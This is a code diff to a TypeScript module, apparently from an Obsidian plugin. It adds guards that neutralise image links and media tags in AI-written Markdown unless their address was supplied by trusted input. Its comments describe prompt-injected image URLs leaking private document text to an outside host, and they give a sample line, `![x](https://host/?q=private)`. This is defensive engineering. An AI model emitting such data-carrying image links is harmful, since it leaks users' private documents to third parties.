@@ -1,3 +1,7 @@
+import { wikimediaThumbnail } from "../core/image-candidates";
+import { youtubeVideoId } from "../core/video-embeds";
+import { webUrlsIn } from "../core/web-sources";
+
 /**
  * Code block languages that only display: highlighted code, plain text, or a mermaid chart (checked by the intake). Any other
  * language may be one a plugin runs or queries (Dataview, JS Engine, Templater, Buttons, Meta Bind, …), so it becomes `text`.
@@ -158,4 +162,77 @@ export function neutralizeAiMarkdown(text: string, options: { topicCard?: boolea
       .replace(/<%/g, `${lt}%`),
     topicCard
   );
+}
+
+/** A tag that loads a picture, sound, video or page; kept only when the very same tag is in the material the program gave. */
+const MEDIA_TAG = /<(?:img|picture|source|video|audio|iframe|frame|embed|object|svg|link)\b[^>]*>/gi;
+/** One inline image, `![alt](dest "title")`, read from the `!`: the destination in angle brackets or one run (one level of parentheses). */
+const INLINE_IMAGE =
+  /!\[[^\]\n[]{0,500}\]\(\s*(<[^>\n]{1,1000}>|(?:[^()\s]|\([^()\s]*\))+)(?:\s+(?:"[^"\n]*"|'[^'\n]*'))?\s*\)/y;
+
+/**
+ * What the program itself gave an AI run to read (the card's own text, the user's words, the original documents, the addresses
+ * its search returned), as the set `guardGivenMedia` trusts: every web address in the texts (and the Wikimedia thumbnail form of
+ * each) and every picture or embed tag in them, verbatim. Never pass text a model wrote (a reply, condensed findings): an
+ * injected address would be laundered into "given".
+ */
+export function mediaGiven(texts: readonly (string | undefined)[]): Set<string> {
+  const given = new Set<string>();
+  for (const text of texts) {
+    if (!text) continue;
+    for (const url of webUrlsIn(text)) {
+      given.add(url);
+      given.add(wikimediaThumbnail(url));
+    }
+    for (const tag of text.match(MEDIA_TAG) ?? []) given.add(tag);
+  }
+  return given;
+}
+
+/** The only host whose picture address stays without being given: its request log is not readable by a page's author. */
+function plainWikimedia(address: string): boolean {
+  if (/[?#@&\\\s]/.test(address)) return false;
+  try {
+    const url = new URL(address);
+    return (
+      url.protocol === "https:" &&
+      url.hostname === "upload.wikimedia.org" &&
+      url.port === "" &&
+      !url.username &&
+      !url.password
+    );
+  } catch {
+    return false;
+  }
+}
+
+/** A vault picture: no scheme, not `//host`, no entity or backslash (either could write a `:` or a second slash). */
+const vaultAddress = (address: string): boolean => !/[:\\]|&[#\w]+;|^\s*(?:\/\/|&)/.test(address);
+
+/**
+ * AI Markdown that may load a picture when Obsidian shows it can carry text to a host the page's author reads
+ * (`![x](https://host/?q=private)`). In a run that held private documents, a web picture stays a picture only when its exact
+ * address is in `given`, or it is a YouTube address, or it is a plain `https://upload.wikimedia.org/` path; a vault picture stays.
+ * Every other `![` is written `\![` (so a reference-style, multi-line or entity-encoded one loads nothing), a web wiki embed
+ * becomes a link, and a loading HTML tag (`<img …>`) that is not in `given` verbatim gets a zero-width space after its `<`.
+ * `old`, when set, is the text an edit starts from: a picture or tag written there already is left alone.
+ */
+export function guardGivenMedia(text: string, given: ReadonlySet<string>, old?: string): string {
+  const allowed = (address: string): boolean => {
+    const bare = address.trim().replace(/^<(.*)>$/s, "$1");
+    return vaultAddress(bare) || given.has(bare) || youtubeVideoId(bare) !== null || plainWikimedia(bare);
+  };
+  const guarded = text
+    .replace(WIKI_EMBED, (match, inner: string) => {
+      const [target, ...alias] = inner.split("|");
+      return /:|^\s*\/\//.test(target) ? `[${alias.join("|") || target.trim()}](${target.trim()})` : match;
+    })
+    .replace(IMAGE_START, (match, slashes: string, at: number, whole: string) => {
+      if (slashes.length % 2) return match;
+      INLINE_IMAGE.lastIndex = at + slashes.length;
+      const image = INLINE_IMAGE.exec(whole);
+      return image && (allowed(image[1]) || old?.includes(image[0])) ? match : `${slashes}\\![`;
+    })
+    .replace(MEDIA_TAG, tag => (given.has(tag) || old?.includes(tag) ? tag : `<\u200b${tag.slice(1)}`));
+  return guarded;
 }
